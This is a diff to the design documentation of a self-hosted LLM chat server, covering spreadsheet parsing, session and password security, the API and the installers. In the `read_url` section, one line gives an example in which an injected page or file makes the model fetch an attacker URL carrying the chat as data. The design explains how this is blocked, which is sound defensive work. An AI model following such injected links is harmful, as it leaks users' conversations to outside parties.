@@ -348,7 +348,8 @@ For Excel, `office_excel.py` separates the named source and polite phrasing from
 operation. The language, style and filter parsers use normalized English or Vietnamese
 cues and retain original identifiers and values. A formula assignment needs an explicit
 destination. Grouped calculations and exports share the typed predicate parser in
-`office_excel_filters.py`, with the words for a comparison from `office_comparisons.py`. A plain group total or mean on a fully shown upload can
+`office_excel_filters.py`, with the words for a comparison and for rows to leave out from
+`office_comparisons.py`. A CSV file takes the same filters. The words for an order come from `office_sorting.py`. A plain group total or mean on a fully shown upload can
 still use normal chat’s table helper. Filtered groups stay in the Office planner.
 Single-sheet calculations can evaluate supported arithmetic with the bounded Excel
 reader. Direct MCP clients still opt in to arithmetic explicitly.
@@ -458,10 +459,11 @@ can have their own limits.
 | Passwords | `accounts.db` `users.pw_hash` | PBKDF2-HMAC-SHA256, 240,000 iterations, 16-byte random salt, format `pbkdf2$<salt>$<hex>`. Minimum **12** characters for every new password (`MIN_PASSWORD`). |
 | Older short passwords | `users.must_change` | Passwords set before the 12-character rule keep working on a PC. On a **public server** (proxy port configured), signing in with one succeeds but sets `must_change`; the sign-in page then asks for a new password and nothing else works until it is changed (setting any password clears the flag). |
 | Sessions | Cookie `llm_session` | `<uid>.<token_version>.<expiry>.<HMAC-SHA256>`; key = `session_secret` in `config.json`; 30 days; `HttpOnly`, `SameSite=Lax`, `Secure` when forwarded/HTTPS. |
+| Sign-out | `accounts.db` `signed_out` | Holds the signature of a session that was signed out until it would have run out, so a copy of its cookie stops working too. Other devices stay signed in. |
 | Sign-out everywhere | `users.token_version` | Incremented on password change and on disabling a user. |
 | Second sign-in step | `accounts.db` `users.second_step` | Optional, per account. RFC 6238 codes (SHA-1, 6 digits, 30 s, one step early or late accepted). JSON with the secret, the last step used, so a code works once, and SHA-256 hashes of 8 recovery codes, which also work once. The secret has to be readable, so it is in `accounts.db` and its backups like the sessions' key is in `config.json`. `/login` asks for the code only after the right password. 10 wrong codes in 15 min lock the account's sign-in from every address (`code:<user id>`). Turning it on or off needs the password, except on this PC, and turning it on signs out the account's other devices. API keys and this PC never need a code. Ways back in: a recovery code, an admin (members), or `set-password` on the server, which turns it off. A version without this feature ignores the column and asks for no code. |
 | API keys | `config.json` `api_keys[]` | Format `sk-local-<32 chars>`; stored as SHA-256 hex; shown once at creation; display prefix only. |
-| Brute force | `accounts.db` `login_failures` | 10 failed logins per client address (§5.1, `Auth.client_ip`) in 15 min → `429`; each failure delayed 1 s. An attempt counts before its password is checked, so parallel attempts can't pass, and at most 2 passwords are checked at a time. Stored in SQLite, so restarts don't reset it; rows older than a day are pruned. A success clears that address. Changing a password counts wrong current passwords the same way, per account (`password:<user id>`). |
+| Brute force | `accounts.db` `login_failures` | 10 failed logins per client address (§5.1, `Auth.client_ip`) in 15 min → `429`; each failure delayed 1 s. An attempt counts before its password is checked, so parallel attempts can't pass, and at most 2 passwords are checked at a time. Stored in SQLite, so restarts don't reset it; rows older than a day are pruned. A success clears that account's failures from the address, not those for other accounts. A name that nobody has takes as long as a wrong password. `/login` takes only JSON, which a page of another website can't send. Changing a password counts wrong current passwords the same way, per account (`password:<user id>`). |
 
 ### 5.5 Network exposure
 
@@ -544,7 +546,8 @@ for parts of the page.
 
 `read_url` and plugins (`ctx.fetch`) use the same `safe_get()`. `read_url` additionally opens only
 links (or sites) **the user typed** in the chat (`hosts_in()` of `ctx.typed_text`: the user's messages
-without attached files and saved chat notes; subdomains and `www.` count as the same site): a page, a
+without attached files and saved chat notes; subdomains and `www.` count as the same site; a bare `setup.py`
+or `README.md` is a file, `https://readme.md` a site): a page, a
 file or a search result can't make the model fetch `https://attacker/?data=<chat>`. `config.json`
 `read_url_any_link: true` lifts that rule.
 
@@ -606,14 +609,14 @@ logs\                stats.db, llama-server.log, llama-server-embeddings.log (.1
 backups\             default folder: llm-backup-YYYYMMDD-HHMMSS.zip and llm-backup-documents\ (§6.6)
 caddy\               server mode: data\ (certificates, account keys), config\, logs\
 config.json          settings (see 16.2)
-accounts.db          users, chats, login failures
+accounts.db          users, chats, login failures, signed-out sessions
 ```
 
 Server-mode permissions (set by the installer with `icacls`, inheritance removed): program folder
 = Administrators and SYSTEM full, Users and both service accounts read/execute; data folder =
 Administrators and SYSTEM full, `NT SERVICE\LLMServer` modify, nobody else; `caddy\` additionally
 `NT SERVICE\LLMCaddy` modify. A backup folder outside the data folder gets the same as the data
-folder.
+folder. A first install closes both folders before it puts anything into them; the services are added at the end.
 
 ### 6.2 `accounts.db`
 
@@ -637,6 +640,7 @@ CREATE TABLE login_failures (                    -- wrong passwords, for the loc
   account TEXT DEFAULT ''            -- the account tried from that address: its sign-in clears only these (added by ALTER TABLE)
 );
 CREATE INDEX idx_login_failures ON login_failures(ip, t);
+CREATE TABLE signed_out (session TEXT PRIMARY KEY, expires REAL);   -- sessions signed out before they ran out
 CREATE TABLE chats (
   id TEXT, user_id TEXT, title TEXT, updated REAL,
   data TEXT,                         -- header or legacy full chat JSON
@@ -922,7 +926,7 @@ failures return 503.
 
 | Field | Type | Default | Notes |
 |---|---|---|---|
-| `messages` | array | — | OpenAI format; `content` may be a string or parts (`text`, `image_url` with data URLs); extra fields (e.g. `tool_calls`) allowed. |
+| `messages` | array | — | OpenAI format; `content` may be a string or parts (`text`, `image_url` with a `data:image/…` URL; a link or a file path → `400`); extra fields (e.g. `tool_calls`) allowed. |
 | `stream` | bool | `false` | SSE when true. |
 | `stream_options.include_usage` | bool | `true` | Set to `false` to omit the usage and speed chunk. Accounting and non-streaming responses are unchanged. |
 | `max_tokens` | int | `--max-tokens` | At least 1. |
@@ -1120,8 +1124,8 @@ An omitted, null or empty-string `format` leaves output unconstrained.
 | Method | Path | Who | Description |
 |---|---|---|---|
 | GET | `/` , `/login` | all | Chat page / sign-in page (`no-store`). |
-| POST | `/login` | all | `{username?, password, code?}` (blank username = admin) → sets cookie; answers `{ok, must_change, min_password}`. `401` with `second_step: true`: the password is right, and the account also needs `code` (from the authenticator app, or a recovery code). |
-| POST | `/logout` | all | Clears cookie. |
+| POST | `/login` | all | JSON only (else `415`): `{username?, password, code?}` (blank username = admin) → sets cookie; answers `{ok, must_change, min_password}`. `401` with `second_step: true`: the password is right, and the account also needs `code` (from the authenticator app, or a recovery code). |
+| POST | `/logout` | all | Ends the session and clears the cookie. |
 | GET | `/api/monitor` | admin | Process counters, rolling timing percentiles, current queue depth and GPU sample. |
 | GET | `/metrics` | admin | Same measurements as Prometheus text. Metric names start with `llm_server_`. |
 | GET | `/health` | signed in | Status, model, vision, ctx, parallel, effective_parallel, queue, `engine_pid`, `watchdog`, embeddings status. |
@@ -1437,6 +1441,21 @@ the table tools, `make_file`, the Office steps and the checks of their results. 
 - `review_document (numbers)` reads a report's figures as `1,234.50` and as `1.234,50` and takes the way that fits the table better.
 - Phone numbers, IDs and IP addresses written with dots (`090.123.456`, `192.168.100.200`) stay text. A version like
   `1.100.200` is read as a number.
+- `number()` and the table tool know the same amounts: `1,200`, `$900`, `12 USD`, `12%` as 0.12, `(40)` as -40. Two
+  currencies in one column get a note, because nothing converts them. A limit of `5` for cells like `12%` is refused.
+- The language of a request (`vietnamese` in a `query`) settles only a guess. What the file shows wins.
+
+**What a date in text means.** `5/1/2026` is 5 January in Vietnam and May 1 in the United States. `office_tools/_dates.py`
+reads it for the same tools and for `project_timeline`. Real Excel dates need none of this.
+
+- `Order.column()` looks for a number above 12 in the column, then in the other columns, then for Vietnamese text. Without
+  any of these the day comes first, and the reply says so. A column with both orders is refused, never sorted as text.
+- `read()` takes `2026-01-31`, `31/1/2026`, `31.01.2026` or `1/31/2026`, also with a time. Other forms, such as `5/1/26` or
+  `5 Jan 2026`, stay text.
+- `analyze_table` turns such a column into dates (`Written`) and shows them as `2026-01-31`. A filter finds them in the
+  file's own style too, such as `Date = 5/1/2026` or `Date contains /2026`.
+- `in_order()` and `sort_keys()` in `_tables.py` are the one way to sort rows: as dates, as numbers, or else as text.
+  Cells that don't fit go to the end, and the reply says so.
 
 **Files for tools** (`FileStore`, global `FILES`, created in `main()` at `<data>/files` or `LLM_FILES_DIR`):
 
@@ -2322,11 +2341,12 @@ notes and the recent unsummarized turns are unchanged.
 2. Unpack the embedded payload into `.install-<id>`. **Steps 2 to 6 run while the old server still
    works**; a failure there removes the unpacked files and changes nothing.
 3. Find Python ≥ 3.10 (py launcher, PATH excluding the Store stub, `Program Files\Python313` and
-   `Python312`) or install 3.12: **server mode** for all users from python.org (Windows Server has no winget; the
-   installer's Authenticode signature must be valid and from the Python Software Foundation); PC mode per user
-   (winget, else python.org). Server mode ignores a Python under `C:\Users`, because the service account can't
+   `Python312`) or install 3.13: **server mode** for all users from python.org (Windows Server has no winget); PC mode
+   per user (winget, else python.org). `Install-Python` runs python.org's installer only if its Authenticode signature
+   is valid and from the Python Software Foundation. 3.13.17 and 3.12.10 are the last of their lines with an installer
+   for Windows. Server mode ignores a Python under `C:\Users`, because the service account can't
    use it. Python's own installer doesn't add a copy for all users next to the same version of one user, so
-   3.13 is installed if this user has 3.12 (`HKCU:\Software\Python\PythonCore`). With both, the installer stops
+   3.12 is installed if this user has 3.13 (`HKCU:\Software\Python\PythonCore`). With both, the installer stops
    and says so.
    3b. If the Microsoft Visual C++ runtime is missing (fresh Windows Server), install it from
    `aka.ms/vs/17/release/vc_redist.x64.exe` (signature checked) in server mode or when elevated;
@@ -2427,7 +2447,7 @@ server mode: `-ServerMode -Domain -AcmeEmail -ProxyPort -WinSWVersion -WinSWSha2
   `tailscale up` if not signed in, then `tailscale serve --bg <port>`; `-Off` runs
   `tailscale serve --https=443 off`. The Settings panel shows the `https://<host>.<tailnet>.ts.net`
   URL and a QR code (read via `tailscale serve status --json`).
-- `enable-lan.ps1`: ensures a password, adds the firewall rule (elevated), warns if the network
+- `enable-lan.ps1`: says that this way isn't encrypted (plain HTTP), ensures a password, adds the firewall rule (elevated), warns if the network
   profile is Public, sets `host` to `0.0.0.0`, restarts the server, prints the LAN URL; `-Off`
   reverts.
 
@@ -2447,7 +2467,7 @@ the same rules.
 | Step | What happens |
 |---|---|
 | Caddy | Latest release from GitHub (`caddy_<v>_windows_amd64.zip`), SHA-512 checked against the release's `checksums.txt`; skipped if `caddy\VERSION.txt` matches. The service keeps running during an update unless Caddy, its `Caddyfile`, WinSW or the service definition changed. `Caddyfile` written for `-Domain` and validated with `caddy validate`. |
-| Service wrapper | **WinSW** `v2.12.0` (`WinSW-x64.exe`, fallback `WinSW.NET461.exe`) from GitHub; SHA-256 printed and checked against `-WinSWSha256` when given. One copy per service with an XML file of the same name. |
+| Service wrapper | **WinSW** `v2.12.0` (`WinSW-x64.exe`, fallback `WinSW.NET461.exe`) from GitHub; its SHA-256 must be one of the two in `Get-WinSW`, or `-WinSWSha256`. Another `-WinSWVersion` without it isn't checked. One copy per service with an XML file of the same name. |
 | `LLMServer` service | Runs `venv\Scripts\python.exe app\supervise.py` with `LLM_SERVICE=1`, `LLM_DATA_DIR`; automatic (delayed) start; on failure restart after 10 s / 1 min / 5 min, reset after 1 h; stop = Ctrl+C to the supervisor first, 30 s timeout; logs in `<data>\logs`, rolled at 10 MB × 5. |
 | `LLMCaddy` service | Runs `caddy.exe run --config Caddyfile --adapter caddyfile` with `XDG_DATA_HOME`/`XDG_CONFIG_HOME` under `<data>\caddy`; same restart policy; logs in `<data>\caddy\logs`. |
 | Accounts | Each service runs as its own virtual account (`sc.exe config <id> obj= "NT SERVICE\<id>"`): no password, no admin rights, access only where granted (§6.1). |
@@ -2528,7 +2548,7 @@ for non-interactive use), `chat --model …` (terminal chat), `backup --config <
 |---|---|---|
 | `host`, `port`, `ctx`, `parallel`, `max_tokens` | installer, Settings | Server options |
 | `llama_server`, `model`, `mmproj`, `embed_model` | installer, model manager, tray updater | Paths |
-| `api_key` | installer `-ApiKey` | Legacy shared key |
+| `api_key` | installer `-ApiKey` | Legacy shared key. The server reads it here; `supervise.py` doesn't put it on the command line, which other programs can see |
 | `api_keys[]` | Connect panel | `{id, name, prefix, hash, user, created, scopes, limits, expires_at}`. `scopes`: what the key may do, `null` = everything a key can. `limits`: any of `tokens_per_day`, `requests_per_minute`, `concurrent`. `expires_at`: Unix seconds or `null` |
 | `password_hash` | set-password / accounts | Mirror of the admin's hash (read by setup scripts) |
 | `session_secret` | server | HMAC key for sessions |
@@ -2596,6 +2616,8 @@ each with its own temporary folder, and replace external systems with fakes:
 | `test_ops.py` | Engine watchdog (crash, chats that wait for the restart, crash loop, freeze — POSIX/slow), no orphan engines, supervisor, tray notifications, engine update + rollback, installer build, PowerShell checks (real parser on Windows) |
 | `test_ui.py` | Playwright: rendering, member view + limit, document citations, phone header, voice input (stand-in recognizer), Markdown/PDF export, self-check panel |
 | `test_number_styles.py` | What a dot marks (`25.000`) in the table tools, `make_file`, Office steps, filters, cell edits and the calculator; phone numbers, IDs and IP addresses stay text |
+| `test_typed_tables.py` | Dates and amounts that a table holds as text: the same totals, groups, filters and order in the table tool and the Office steps |
+| `test_office_comparisons.py`, `test_office_sorting.py` | Every way to say a comparison, an order or rows to leave out, in both languages |
 | `test_install_settings.py` | What an update keeps in `config.json`: the rules, and each installer's own step |
 | `test_docs.py` | The areas in CLAUDE.md, sections and links in the documents, and that every file says what it is |
 | `test_vision_file.py` | Which vision file belongs to a model, switching to a text-only model, and what both installers do with it on an update |
@@ -2697,8 +2719,9 @@ with `$LASTEXITCODE` checks, `ConvertTo-Json -Depth 10`, nested JSON edited via 
 - `install-tests.yml` installs server mode on Windows Server and Linux for real, but with the CPU engine, a tiny
   model and Caddy's own certificates. Service accounts with CUDA, certificates from a public authority, the VC++
   runtime install and the 24/40 GB presets still need a first real run.
-- The WinSW download is checked by an optional SHA-256 only (`-WinSWSha256`); Caddy by its
-  release checksum file (integrity, not a signature).
+- Caddy's download is checked by its release checksum file (integrity, not a signature).
+- Home network access is plain HTTP: anybody in that network can read what is sent. The script and the README say so;
+  phone access (Tailscale) and server mode are encrypted.
 - The lockout is per client address; an attacker with many addresses is slowed only by the
   1-second delay and the 12-character minimum.
 - One chat model at a time; switching models restarts the engine. Engines on further GPUs run the same model
@@ -2862,7 +2885,8 @@ supervisor in this case.
 
 Install folder `~/.local/share/llm-server` (data in it unless `--data-dir`), a systemd **user** unit
 (`~/.config/systemd/user/llm-server.service`, same restart policy) when `systemctl --user` works,
-else a background supervisor. `--listen-all` binds 0.0.0.0 (no firewall change). No tray, no Tailscale
+else a background supervisor. The data folder is open to its owner only (`700`), and new files too (`umask 077` in
+`install.sh` and `run.sh`, `UMask=0077` in the unit), also backups in another folder. `--listen-all` binds 0.0.0.0 (no firewall change). No tray, no Tailscale
 helper.
 
 ### 23.4 Scripts
